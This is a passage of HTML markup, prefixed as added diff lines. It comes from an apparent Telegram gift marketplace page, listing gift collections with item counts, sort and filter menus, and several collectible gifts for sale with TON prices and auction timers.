+<div class="tm-main-filters-count">3,151</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Mighty Arms" data-value="mightyarm" href="/gifts/mightyarm">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/mightyarm/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Mighty Arms</div>
+<div class="tm-main-filters-count">1,435</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Mini Oscars" data-value="minioscar" href="/gifts/minioscar">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/minioscar/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Mini Oscars</div>
+<div class="tm-main-filters-count">1,946</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Money Pots" data-value="moneypot" href="/gifts/moneypot">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/moneypot/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Money Pots</div>
+<div class="tm-main-filters-count">6,502</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Moon Pendants" data-value="moonpendant" href="/gifts/moonpendant">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/moonpendant/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Moon Pendants</div>
+<div class="tm-main-filters-count">10,379</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Mousse Cakes" data-value="moussecake" href="/gifts/moussecake">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/moussecake/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Mousse Cakes</div>
+<div class="tm-main-filters-count">4,212</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Nail Bracelets" data-value="nailbracelet" href="/gifts/nailbracelet">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/nailbracelet/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Nail Bracelets</div>
+<div class="tm-main-filters-count">1,508</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Neko Helmets" data-value="nekohelmet" href="/gifts/nekohelmet">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/nekohelmet/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Neko Helmets</div>
+<div class="tm-main-filters-count">3,414</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Party Sparklers" data-value="partysparkler" href="/gifts/partysparkler">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/partysparkler/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Party Sparklers</div>
+<div class="tm-main-filters-count">17,827</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Perfume Bottles" data-value="perfumebottle" href="/gifts/perfumebottle">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/perfumebottle/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Perfume Bottles</div>
+<div class="tm-main-filters-count">1,918</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Pet Snakes" data-value="petsnake" href="/gifts/petsnake">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/petsnake/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Pet Snakes</div>
+<div class="tm-main-filters-count">7,299</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Plush Pepes" data-value="plushpepe" href="/gifts/plushpepe">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/plushpepe/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Plush Pepes</div>
+<div class="tm-main-filters-count">2,368</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Precious Peaches" data-value="preciouspeach" href="/gifts/preciouspeach">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/preciouspeach/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Precious Peaches</div>
+<div class="tm-main-filters-count">1,993</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Pretty Posies" data-value="prettyposy" href="/gifts/prettyposy">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/prettyposy/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Pretty Posies</div>
+<div class="tm-main-filters-count">2,965</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Rare Birds" data-value="rarebird" href="/gifts/rarebird">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/rarebird/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Rare Birds</div>
+<div class="tm-main-filters-count">1,144</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Record Players" data-value="recordplayer" href="/gifts/recordplayer">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/recordplayer/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Record Players</div>
+<div class="tm-main-filters-count">4,572</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Restless Jars" data-value="restlessjar" href="/gifts/restlessjar">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/restlessjar/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Restless Jars</div>
+<div class="tm-main-filters-count">6,818</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Sakura Flowers" data-value="sakuraflower" href="/gifts/sakuraflower">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/sakuraflower/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Sakura Flowers</div>
+<div class="tm-main-filters-count">10,859</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Santa Hats" data-value="santahat" href="/gifts/santahat">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/santahat/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Santa Hats</div>
+<div class="tm-main-filters-count">9,920</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Scared Cats" data-value="scaredcat" href="/gifts/scaredcat">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/scaredcat/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Scared Cats</div>
+<div class="tm-main-filters-count">12,950</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Sharp Tongues" data-value="sharptongue" href="/gifts/sharptongue">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/sharptongue/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Sharp Tongues</div>
+<div class="tm-main-filters-count">3,493</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Signet Rings" data-value="signetring" href="/gifts/signetring">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/signetring/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Signet Rings</div>
+<div class="tm-main-filters-count">6,426</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Skull Flowers" data-value="skullflower" href="/gifts/skullflower">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/skullflower/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Skull Flowers</div>
+<div class="tm-main-filters-count">6,237</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Sky Stilettos" data-value="skystilettos" href="/gifts/skystilettos">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/skystilettos/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Sky Stilettos</div>
+<div class="tm-main-filters-count">4,050</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Sleigh Bells" data-value="sleighbell" href="/gifts/sleighbell">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/sleighbell/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Sleigh Bells</div>
+<div class="tm-main-filters-count">3,298</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Snake Boxes" data-value="snakebox" href="/gifts/snakebox">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/snakebox/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Snake Boxes</div>
+<div class="tm-main-filters-count">5,894</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Snoop Cigars" data-value="snoopcigar" href="/gifts/snoopcigar">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/snoopcigar/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Snoop Cigars</div>
+<div class="tm-main-filters-count">12,943</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Snoop Doggs" data-value="snoopdogg" href="/gifts/snoopdogg">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/snoopdogg/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Snoop Doggs</div>
+<div class="tm-main-filters-count">40,735</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Snow Globes" data-value="snowglobe" href="/gifts/snowglobe">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/snowglobe/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Snow Globes</div>
+<div class="tm-main-filters-count">4,694</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Snow Mittens" data-value="snowmittens" href="/gifts/snowmittens">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/snowmittens/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Snow Mittens</div>
+<div class="tm-main-filters-count">3,936</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Spiced Wines" data-value="spicedwine" href="/gifts/spicedwine">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/spicedwine/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Spiced Wines</div>
+<div class="tm-main-filters-count">10,297</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Spring Baskets" data-value="springbasket" href="/gifts/springbasket">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/springbasket/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Spring Baskets</div>
+<div class="tm-main-filters-count">7,706</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Spy Agarics" data-value="spyagaric" href="/gifts/spyagaric">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/spyagaric/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Spy Agarics</div>
+<div class="tm-main-filters-count">27,175</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Star Notepads" data-value="starnotepad" href="/gifts/starnotepad">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/starnotepad/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Star Notepads</div>
+<div class="tm-main-filters-count">6,587</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Stellar Rockets" data-value="stellarrocket" href="/gifts/stellarrocket">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/stellarrocket/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Stellar Rockets</div>
+<div class="tm-main-filters-count">12,217</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Swag Bags" data-value="swagbag" href="/gifts/swagbag">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/swagbag/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Swag Bags</div>
+<div class="tm-main-filters-count">15,351</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Swiss Watches" data-value="swisswatch" href="/gifts/swisswatch">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/swisswatch/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Swiss Watches</div>
+<div class="tm-main-filters-count">9,101</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Tama Gadgets" data-value="tamagadget" href="/gifts/tamagadget">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/tamagadget/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Tama Gadgets</div>
+<div class="tm-main-filters-count">8,572</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Top Hats" data-value="tophat" href="/gifts/tophat">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/tophat/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Top Hats</div>
+<div class="tm-main-filters-count">7,058</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Toy Bears" data-value="toybear" href="/gifts/toybear">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/toybear/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Toy Bears</div>
+<div class="tm-main-filters-count">27,772</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Trapped Hearts" data-value="trappedheart" href="/gifts/trappedheart">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/trappedheart/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Trapped Hearts</div>
+<div class="tm-main-filters-count">9,075</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="UFC Strikes" data-value="ufcstrike" href="/gifts/ufcstrike">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/ufcstrike/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">UFC Strikes</div>
+<div class="tm-main-filters-count">3,918</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Valentine Boxes" data-value="valentinebox" href="/gifts/valentinebox">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/valentinebox/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Valentine Boxes</div>
+<div class="tm-main-filters-count">2,641</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Victory Medals" data-value="victorymedal" href="/gifts/victorymedal">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/victorymedal/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Victory Medals</div>
+<div class="tm-main-filters-count">5,922</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Vintage Cigars" data-value="vintagecigar" href="/gifts/vintagecigar">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/vintagecigar/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Vintage Cigars</div>
+<div class="tm-main-filters-count">7,256</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Voodoo Dolls" data-value="voodoodoll" href="/gifts/voodoodoll">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/voodoodoll/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Voodoo Dolls</div>
+<div class="tm-main-filters-count">9,496</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Westside Signs" data-value="westsidesign" href="/gifts/westsidesign">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/westsidesign/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Westside Signs</div>
+<div class="tm-main-filters-count">3,640</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Whip Cupcakes" data-value="whipcupcake" href="/gifts/whipcupcake">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/whipcupcake/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Whip Cupcakes</div>
+<div class="tm-main-filters-count">8,819</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Winter Wreaths" data-value="winterwreath" href="/gifts/winterwreath">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/winterwreath/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Winter Wreaths</div>
+<div class="tm-main-filters-count">7,044</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Witch Hats" data-value="witchhat" href="/gifts/witchhat">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/witchhat/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Witch Hats</div>
+<div class="tm-main-filters-count">29,354</div>
+</a> <a class="tm-main-filters-item js-filter-item js-choose-collection-item" data-keywords="Xmas Stockings" data-value="xmasstocking" href="/gifts/xmasstocking">
+<div class="tm-main-filters-photo">
+<img src="/file/gifts/xmasstocking/thumb.webp"/>
+</div>
+<div class="tm-main-filters-name">Xmas Stockings</div>
+<div class="tm-main-filters-count">8,847</div>
+</a>
+</div>
+</div>
+</div>
+</div>
+</form>
+</div>
+<div class="tm-main-catalog-content">
+<section class="tm-section clearfix js-search-results">
+<div class="tm-section-header">
+<h2 class="tm-section-header-text">
+      Top Gifts
+    </h2>
+<div class="btn-group tm-dropdown">
+<button class="btn btn-default dropdown-toggle icon-after" data-toggle="dropdown">
+      For sale
+    </button>
+<ul class="dropdown-menu">
+<li><a class="dropdown-menu-item js-main-search-dd-item" data-field="filter" data-value="" href="/gifts?sort=ending">All gifts</a></li><li><a class="dropdown-menu-item js-main-search-dd-item" data-field="filter" data-value="auction" href="/gifts?sort=ending&amp;filter=auction">On auction</a></li><li><a class="dropdown-menu-item js-main-search-dd-item" data-field="filter" data-value="sold" href="/gifts?sort=ending&amp;filter=sold">Sold</a></li><li class="selected"><a class="dropdown-menu-item js-main-search-dd-item" data-field="filter" data-value="sale" href="/gifts?sort=ending&amp;filter=sale">For sale</a></li>
+</ul>
+</div>
+<div class="btn-group tm-dropdown">
+<button class="btn btn-default dropdown-toggle icon-after" data-toggle="dropdown">
+      Ending soon
+    </button>
+<ul class="dropdown-menu">
+<li><a class="dropdown-menu-item js-main-search-dd-item" data-field="sort" data-value="price_desc" href="/gifts?sort=price_desc&amp;filter=sale">Price high to low</a></li><li><a class="dropdown-menu-item js-main-search-dd-item" data-field="sort" data-value="price_asc" href="/gifts?sort=price_asc&amp;filter=sale">Price low to high</a></li><li><a class="dropdown-menu-item js-main-search-dd-item" data-field="sort" data-value="listed" href="/gifts?sort=listed&amp;filter=sale">Recently listed</a></li><li class="selected"><a class="dropdown-menu-item js-main-search-dd-item" data-field="sort" data-value="ending" href="/gifts?sort=ending&amp;filter=sale">Ending soon</a></li>
+</ul>
+</div>
+<div class="btn-group tm-btn-group wide-only">
+<a class="btn btn-default icon-after icon-filter-view-list js-main-search-dd-item selected" data-field="view" data-value="list" href="/gifts?sort=ending&amp;filter=sale&amp;view=list"></a><a class="btn btn-default icon-after icon-filter-view-grid js-main-search-dd-item" data-field="view" data-value="" href="/gifts?sort=ending&amp;filter=sale"></a>
+</div>
+</div>
+<div class="tm-table-wrap js-autoscrollable">
+<table class="table tm-table tm-table-fixed">
+<thead>
+<tr>
+<th style="--wide-width:45%;--thin-width:55%">Telegram gift</th>
+<th class="thin-last-col" style="--wide-width:20%;--thin-width:45%">Value</th>
+<th class="wide-last-col wide-only" style="--wide-width:35%">Status</th>
+</tr>
+</thead>
+<tfoot class="js-autoscroll-foot">
+<tr class="tm-row-selectable">
+<td colspan="3">
+<a class="table-cell table-cell-more js-load-more" data-next-offset="60">
+          Show more
+        </a>
+</td>
+</tr>
+</tfoot>
+<tbody class="tm-high-cells js-autoscroll-body">
+<tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/berrybox-125?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/berrybox-125.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Berry Box #125</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Berryllium, Orange, Butterfly</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/berrybox-125?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">50</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2025-09-03T04:51:50+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/berrybox-125?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2025-09-03T04:51:50+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/evileye-6699?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/evileye-6699.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Evil Eye #6699</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Pink Eye, Neon Blue, Flying Witch</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/evileye-6699?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">26</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2025-09-19T10:44:04+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/evileye-6699?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2025-09-19T10:44:04+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/spicedwine-40272?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/spicedwine-40272.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Spiced Wine #40272</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Greenwein, Carrot Juice, Dice</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/spicedwine-40272?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">4</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2025-10-06T20:27:50+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/spicedwine-40272?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2025-10-06T20:27:50+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/eternalrose-14086?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/eternalrose-14086.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Eternal Rose #14086</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Quantum, Caramel, Blood Drop</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/eternalrose-14086?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">79</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2025-10-10T15:40:26+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/eternalrose-14086?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2025-10-10T15:40:26+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/skullflower-15181?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/skullflower-15181.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Skull Flower #15181</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Chromium, Satin Gold, Crystal Ball</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/skullflower-15181?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">101</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2025-10-25T21:33:52+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/skullflower-15181?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2025-10-25T21:33:52+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/signetring-3914?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/signetring-3914.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Signet Ring #3914</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">White Gold, Onyx Black, The Eye</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/signetring-3914?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">150</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2025-10-29T19:15:13+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/signetring-3914?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
+<div class="table-cell-desc"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="text" datetime="2025-10-29T19:15:13+00:00">0 seconds</time> left</div><div class="tm-timer-end">Auction will close soon</div></div></div>
+</a>
+</td>
+</tr> <tr class="tm-row-selectable table-row-thumbed">
+<td>
+<a class="table-cell table-cell-thumbed" href="/gift/homemadecake-165468?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<img class="tm-cell-thumb" src="https://nft.fragment.com/gift/homemadecake-165468.medium.jpg"/>
+<div class="table-cell-value-row">
+<div class="table-cell-value tm-value">Homemade Cake #165468</div>
+<div class="table-cell-status-thin thin-only tm-status-avail">For sale</div>
+</div>
+<div class="table-cell-desc tm-nowrap">Red Velvet, Ivory White, Seahorse</div>
+</a>
+</td>
+<td class="thin-last-col">
+<a class="table-cell" href="/gift/homemadecake-165468?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value icon-before icon-ton">20</div>
+<div class="table-cell-desc"><div class="thin-only"><div class="tm-timer-wrap js-timer-wrap"><div class="tm-timer"><time data-relative="short-text" datetime="2025-11-02T22:47:30+00:00">0 seconds</time> left</div><div class="tm-timer-end">Will close soon</div></div></div><div class="wide-only">Sale price</div></div>
+</a>
+</td>
+<td class="wide-last-col wide-only">
+<a class="table-cell" href="/gift/homemadecake-165468?collection=all&amp;sort=ending&amp;filter=sale&amp;view=list">
+<div class="table-cell-value tm-value tm-status-avail">For sale</div>
